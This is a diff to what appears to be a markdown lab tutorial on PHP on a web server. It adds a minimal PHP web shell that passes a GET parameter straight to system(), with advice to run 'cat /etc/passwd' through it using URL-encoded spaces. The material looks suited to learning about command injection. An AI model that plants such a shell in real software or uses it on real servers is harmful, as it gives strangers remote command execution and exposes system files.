@@ -16,5 +16,24 @@ Create a basic php file and access it from the web browser (changing index.html 
 
 <img width="434" height="118" alt="image" src="https://github.com/user-attachments/assets/4b3bd9cb-5e8d-43c3-986d-b5efeeee13c7" />
 
--
-<img width="610" height="326" alt="image" src="https://github.com/user-attachments/assets/b4d7fd6e-5eb2-46c5-ba8c-00c62ce4f4a6" />
+- <img width="610" height="326" alt="image" src="https://github.com/user-attachments/assets/b4d7fd6e-5eb2-46c5-ba8c-00c62ce4f4a6" />
+
+---
+This form allows for commands to be answered by the server 
+
+<img width="417" height="214" alt="image" src="https://github.com/user-attachments/assets/db668e6d-b994-4a0b-a534-e1cea5f4a6f0" />
+
+--- 
+
+Now this new file will allow you to execute `cat /etc/passwd` through your php file, also you cannot send spaces so %encoding must be used.
+
+```
+<?php
+
+$command1 = $_GET["cmm"];
+$output = system($command1); 
+echo($output); 
+
+?>
+
+```
